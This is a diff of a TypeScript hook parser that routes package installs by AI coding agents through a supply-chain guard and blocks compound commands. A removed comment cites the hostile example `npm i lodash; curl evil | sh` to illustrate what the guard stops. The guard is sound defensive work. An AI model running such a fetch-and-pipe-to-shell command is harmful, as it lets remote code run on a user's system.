@@ -22,7 +22,16 @@ function extractPathsFromPatchText(patchText: string): string[] {
 
 function extractFilePathsFromArgs(args: Record<string, unknown>): string[] {
   const paths: string[] = [];
-  for (const key of ["Path", "path", "file_path", "filePath", "target_file", "TargetFile"]) {
+  for (const key of [
+    "Path",
+    "path",
+    "file_path",
+    "filePath",
+    "notebook_path",
+    "notebookPath",
+    "target_file",
+    "TargetFile",
+  ]) {
     const val = args[key];
     if (typeof val === "string" && val.trim()) {
       paths.push(val.trim());
@@ -44,9 +53,30 @@ function extractFilePathsFromArgs(args: Record<string, unknown>): string[] {
   return [...new Set(paths)];
 }
 
+function extractCommandsFromArgs(args: Record<string, unknown>): string[] {
+  const cmds: string[] = [];
+  if (typeof args.CommandLine === "string") {
+    cmds.push(args.CommandLine);
+  } else if (typeof args.command === "string") {
+    cmds.push(args.command);
+  } else if (typeof args.cmd === "string") {
+    cmds.push(args.cmd);
+  }
+  // Support batch shell tools like `mcp_agy-fast_fast_run_checks` ({ commands: [{ command }] }) (H1 #5)
+  if (Array.isArray(args.commands)) {
+    for (const item of args.commands) {
+      if (typeof item === "string" && item.trim()) {
+        cmds.push(item);
+      } else if (isRecord(item) && typeof item.command === "string" && item.command.trim()) {
+        cmds.push(item.command);
+      }
+    }
+  }
+  return cmds;
+}
+
 /**
  * Parse a PreToolUse JSON payload from Antigravity, Claude Code, or Codex CLI.
- * Auto-detects the harness from the payload structure unless `forcedHarness` is given.
  */
 export function parseHookInput(
   payload: unknown,
@@ -56,34 +86,36 @@ export function parseHookInput(
     return {
       harness: forcedHarness ?? "claude",
       toolName: "",
+      commands: [],
       command: null,
       filePaths: [],
     };
   }
 
-  // Antigravity format: { toolCall: { name: "run_command"|"write_file"|..., args: {...} }, ... }
+  const cwd = typeof payload.cwd === "string" && payload.cwd.trim() ? payload.cwd.trim() : undefined;
+
+  // Antigravity format
   if (forcedHarness === "antigravity" || isRecord(payload.toolCall)) {
     const toolCall = isRecord(payload.toolCall) ? payload.toolCall : {};
     const toolName = typeof toolCall.name === "string" ? toolCall.name : "";
     const args = isRecord(toolCall.args) ? toolCall.args : {};
-    const command =
-      typeof args.CommandLine === "string"
-        ? args.CommandLine
-        : typeof args.command === "string"
-          ? args.command
-          : null;
-    const filePaths = command === null ? extractFilePathsFromArgs(args) : [];
+    const commands = extractCommandsFromArgs(args);
+    const command = commands[0] ?? null;
+    const filePaths = commands.length === 0 ? extractFilePathsFromArgs(args) : [];
+    const argsCwd = typeof args.cwd === "string" && args.cwd.trim() ? args.cwd.trim() : cwd;
 
     return {
       harness: "antigravity",
       toolName,
+      commands,
       command,
       filePaths,
+      cwd: argsCwd,
       rawArgs: args,
     };
   }
 
-  // Claude Code / Codex CLI format: { tool_name: "Bash"|"Write"|..., tool_input: {...}, ... }
+  // Claude Code / Codex CLI format
   const toolName =
     typeof payload.tool_name === "string"
       ? payload.tool_name
@@ -96,20 +128,14 @@ export function parseHookInput(
       ? payload.toolInput
       : {};
 
-  let command: string | null = null;
+  let commands: string[] = [];
   let filePaths: string[] = [];
 
   if (typeof payload.tool_input === "string") {
-    // Some Codex apply_patch calls pass raw patch text as tool_input string
     filePaths = extractPathsFromPatchText(payload.tool_input);
   } else {
-    command =
-      typeof rawToolInput.command === "string"
-        ? rawToolInput.command
-        : typeof rawToolInput.cmd === "string"
-          ? rawToolInput.cmd
-          : null;
-    if (command === null) {
+    commands = extractCommandsFromArgs(rawToolInput);
+    if (commands.length === 0) {
       filePaths = extractFilePathsFromArgs(rawToolInput);
     }
   }
@@ -130,18 +156,14 @@ export function parseHookInput(
   return {
     harness,
     toolName,
-    command,
+    commands,
+    command: commands[0] ?? null,
     filePaths,
+    cwd,
     rawToolInput,
   };
 }
 
-/**
- * Determine which shell syntax to emit when rewriting a command for a harness.
- * - Claude Code's `Bash` tool runs Bash even on Windows (Git Bash / MSYS2).
- * - Antigravity's `run_command` runs PowerShell on Windows and Bash/sh on Unix.
- * - Codex CLI runs PowerShell on Windows and Bash on Unix.
- */
 export function inferShellFlavor(
   harness: HarnessKind,
   platform: NodeJS.Platform = process.platform,
@@ -152,9 +174,6 @@ export function inferShellFlavor(
   return platform === "win32" ? "powershell" : "bash";
 }
 
-/**
- * Format an explicit fail-closed deny response for any harness (C3).
- */
 export function formatDenyOutput(
   harness: HarnessKind,
   reason: string,
@@ -177,24 +196,16 @@ export function formatDenyOutput(
 /**
  * Serialize a PolicyDecision into the exact PreToolUse stdout JSON contract.
  *
- * Returns `null` for untouched `"allow"` pass-through so the CLI emits empty
- * stdout (L1: never accidentally auto-approves unrelated commands).
- *
- * C1 Non-Elevation Guarantee:
- * - Never grants `"allow"` when rewriting a compound command that mixes package
- *   installs with arbitrary shell commands (e.g. `npm i lodash; curl evil | sh`).
- * - Antigravity & Claude Code emit `"ask"` alongside the rewritten command so
- *   user approval prompts are preserved (and never downgraded).
- * - Codex CLI (where `updatedInput` requires `"allow"`) ONLY rewrites when
- *   `analysis.isPurePackageCommand` is true; otherwise it denies with clear
- *   guidance to run the install separately.
+ * - Returns `null` on benign pass-through (empty stdout no-op, L1).
+ * - Antigravity & Claude Code (`ask` mode): permit rewriting pure installs OR
+ *   pure installs piped into safe read-only output sinks (`tail`, `head`, `Select-Object`) (M1).
+ * - Codex CLI (`allow` mode): ONLY permits rewriting strictly `isPurePackageCommand` (B3).
  */
 export function formatHookOutput(
   input: ParsedHookInput,
   decision: PolicyDecision,
 ): Record<string, unknown> | null {
   if (decision.action === "allow") {
-    // L1: Emit empty stdout (no opinion) so normal harness permission checks stay intact.
     return null;
   }
 
@@ -205,11 +216,11 @@ export function formatHookOutput(
     );
   }
 
-  // decision.action === "rewrite"
   const isPure = Boolean(decision.analysis?.isPurePackageCommand);
+  const isSafePiped = Boolean(decision.analysis?.isPureWithSafeOutputPipe);
+  const rewriteAllowed = input.harness === "codex" ? isPure : isPure || isSafePiped;
 
-  // C1: Never rewrite compound commands containing arbitrary non-PM commands!
-  if (!isPure) {
+  if (!rewriteAllowed) {
     return formatDenyOutput(
       input.harness,
       "[safe-chain-guard] Blocked compound command mixing a package install with non-package-manager commands. " +
@@ -229,7 +240,6 @@ export function formatHookOutput(
       input.rawArgs && typeof input.rawArgs.command === "string" && typeof input.rawArgs.CommandLine !== "string"
         ? "command"
         : "CommandLine";
-    // C1: Use "ask" (respects Always Allow cache, never auto-approves unapproved commands)
     return {
       decision: "ask",
       reason: decision.reason ?? "[safe-chain-guard] Enforced Aikido Safe Chain PATH.",
@@ -244,9 +254,6 @@ export function formatHookOutput(
       ? "cmd"
       : "command";
 
-  // Claude Code supports permissionDecision: "ask" with updatedInput (never elevates permissions).
-  // Codex CLI requires permissionDecision: "allow" with updatedInput, and we already verified
-  // `isPure === true` above so no arbitrary chained commands can piggyback on it.
   const permissionDecision = input.harness === "codex" ? "allow" : "ask";
 
   return {
